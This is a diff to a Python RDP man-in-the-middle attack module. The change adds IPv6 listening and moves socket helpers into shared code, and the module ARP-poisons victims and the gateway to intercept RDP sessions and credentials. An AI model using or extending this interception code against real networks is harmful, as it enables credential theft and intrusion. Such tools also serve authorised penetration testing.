@@ -35,7 +35,8 @@ import threading
 from .. import certreq
 from ..certs import CertStore, upstream_context
 from ..logging_utils import cred, log
-from ..net import ARPSpoofer, NetRedirect, Shutdown, exclude_targets, expand_targets
+from ..net import (ARPSpoofer, NetRedirect, Shutdown, exclude_targets, expand_targets,
+                   is_ipv6, listen_socket, original_dst)
 
 # RDP negotiation (MS-RDPBCGR) - protocol bitmask
 PROTOCOL_SSL = 1
@@ -46,19 +47,13 @@ NEG_REQ, NEG_RSP, NEG_FAILURE = 0x01, 0x02, 0x03
 SEC_ENCRYPT, SEC_INFO_PKT = 0x0008, 0x0040
 INFO_UNICODE = 0x00000001
 
-# getsockopt to recover the original destination after REDIRECT (Linux/Netfilter)
-SO_ORIGINAL_DST = 80
-
 
 def _original_dst(sock):
     """(ip, port) destination before REDIRECT, or None if unavailable."""
     try:
-        data = sock.getsockopt(socket.SOL_IP, SO_ORIGINAL_DST, 16)
+        return original_dst(sock)
     except OSError:
         return None
-    port = struct.unpack("!H", data[2:4])[0]
-    ip = socket.inet_ntoa(data[4:8])
-    return ip, port
 
 
 def _recv_exact(sock, n):
@@ -526,13 +521,10 @@ def run(args):
                  "(machine=%s dc=%s domain=%s)",
                  args.machine_account, args.dc_ip, args.domain)
 
-    srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    srv.bind(("0.0.0.0", port))
-    srv.listen(100)
-    log.info("[TLS] RDP MITM listening on :%d", port)
+    srv = listen_socket(args.listen_addr, port)
+    log.info("[TLS] RDP MITM listening on [%s]:%d", args.listen_addr, port)
 
-    redirect = NetRedirect([port], port, only_ips=servers)
+    redirect = NetRedirect([port], port, only_ips=servers, ipv6=is_ipv6(args.listen_addr))
     shutdown = Shutdown()
     spoofer = None
 
@@ -549,7 +541,8 @@ def run(args):
     if not args.no_arp:
         # poison the victims AGAINST the RDP servers (direct intra-subnet traffic)
         # AND the gateway (servers outside the subnet).
-        spoofer = ARPSpoofer(victims, args.gateway, args.interface, extra_peers=servers)
+        spoofer = ARPSpoofer(victims, args.gateway, args.interface,
+                             extra_peers=[s for s in servers if not is_ipv6(s)])
         spoofer.start()
         shutdown.register(spoofer.stop)
 
